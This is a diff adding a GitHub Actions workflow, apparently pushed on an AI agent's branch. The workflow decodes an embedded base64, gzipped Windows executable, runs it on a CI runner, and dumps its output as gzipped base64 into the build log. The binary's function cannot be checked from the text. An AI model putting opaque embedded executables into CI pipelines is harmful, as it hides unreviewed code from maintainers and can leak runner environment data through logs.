@@ -1,0 +1,42 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: crtenvlong
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > crtenvlong.exe
+          H4sIAMyiLmsC/+1Xa2wUVRQ+006bbSm7G3V/4CPMJqsxGJd57ViM1S3p0hJLWFotDUbLujvQrdsdMp2ljZrYsqxh2jRKIqgRFMQfBp8INhR5FCoFpUVsIaFE
+          DCA/FpS0EsSCpeO9M7t9sbQY+k9Ocnbu/e45557z3Xtn7i5YUgcEAJAwVtwwudQhNc/cZYYdWV32nURxl/25ymANtUKWlsu+asrvC4clhXpZpORImAqGqYKF
+          pVS1FBCdDgCvB6CYIMF9su1oMt4ZSCOmEWYA06iErAlNZoXbaQCZCST5BCpt2Ccd3DHd0JoIYB0JlZSlFMBTExVnTYN+9ChAdg/C7ctxZJ87wbhTEesU9Pw8
+          M5GQ6WbyUYilTjngU3wA5wkDwDVDzk1r5HYaZtB5EhnSqedEdm1OWQxJftBrwrXp8cw32c2Fu/K/krKqvzTbGcoNW4B2Q+sDqBV/HOGVktUNVYRmO44QtSNe
+          gW0123nUa52NjfC+rZql2U6ijvcQ6cDBmLai+tcJAprdROSqeq4KSryLNBcOrNn+QHbl7U0FDrLJxLQ1zMkEwh3J0jJINIr8DpDwfOniMi/Tto1gLnnUHEcT
+          HwPkEx0i1P7oMWB++MYXvZZRm9m41ozgNWtNyNGyt3uZ+k5WUacb8uccjpzueBOjsOzQagFjgOa9gowPgR+X1E1iII4BfVos20P7/tE0bfNhci7kaekAkez4
+          ggwAHVjzXif6dW/B7caPMDeFkVOt+LSqferlnouxbsVcGN1PRjVTpG8fZqQ5Z88gCleoXla7ei5Gz1nUn+v3L15zor6Ljl7PtrScsLT0WuaeSs70G5lipoXq
+          hej+wahG1LYm7b5L2jUXEep03Oioxw55eAAqTTrDA5it70m1g0Hz96u9PfFYG86vXc/vkp6fEeS/Jfn0JEnGY2kJg6RHzi3SpSpNFM6UtOuZxtos69pHHPfh
+          Vx3yPpqe8K4/Qg8HMOauNFOjKp10ccckVZt+i6QMDvF+0WxgT3A4lQTeSJuEwAJU+Z2UtiFtwtLMyCfB/KAe3jTle+T+yUr0wfgSt0/fO5Q8eejEJyMdI1Id
+          vg/zkdO8yKn4NjR8lXQQrZgENW6JdaPji6K9VPHCi+36G0Sz/YJfWaTD4DCa67es3jSesSoiNWOi4dSUizIyDvqAQZEHH/Mb6JjvGUXRF5gij3pdPXobFP0N
+          KQpboP6JKbqBKGriHQ1DeKktq9ch0yY9q4Zruve0eOsw1JxP6K4dDTiMHS2kkehUvI9KYeJljObp+095ZAyZD0FqMp9JrkuZd/MICqM+Fju7MIA/F1eYq+rZ
+          skXeSmwy+puhurArjtTeeVemXMh6gAykpfnPeoqN3zwISeHlTvDLihheidtPUjWKT1amZ4/BxHAAIcm7Y+Iebx13v9hAjbQ77cb9ePcorBdhV6jUd5McNDYL
+          aS7SIqTlSF9F2mg3xtej5yakW5G2ID1gvzM/gPxAoEz0K5IsBjx1fnGFEpTCRb5wICTKaNRTF1S8suQXa2pQr1BUin01ikeWJTyI+6VKwLDG/RKxWlopThAO
+          SsdFWCwHFXFeUHevEGU5LGG0YkUEcz7SqsCzV9QOw7BcNFqviHJYDHGsMxAKQXXNSrRYenNCsRr/CTLobNpCz6Dt9Gyap/NpPx2kG+iN9A56F32QPkb30mfp
+          y/QAbWJmMDOZh5nHmCijMm8xnzE7mF3MQeYI0888yjpZnp3PLmH9bJCV2Ai7in2P/YTdyn7FfsvuZX9iT7C/sn3sADvEZnEWjuGCnMRFuEbube59biv3NdfK
+          /cj1cL3cee4C18fdxxfzJXw5X83X8Kv49fwG/mP+U/44f5r/nR/kM1zTXPe4nnBJrojrNdcHri9dLa7drnuFGcJMgRZyhflCiVAuVAph4Q1hrfCusFHYIty9
+          74+XfwFmkyYNABAAAA==
+          B64
+          set +e
+          timeout 60 ./crtenvlong.exe < /dev/null > crtenvlong.txt
+          echo "exit=$?"
+          sha256sum crtenvlong.txt
+          echo BEGIN-crtenvlong
+          gzip -9c crtenvlong.txt | base64 -w 4000
+          echo END-crtenvlong
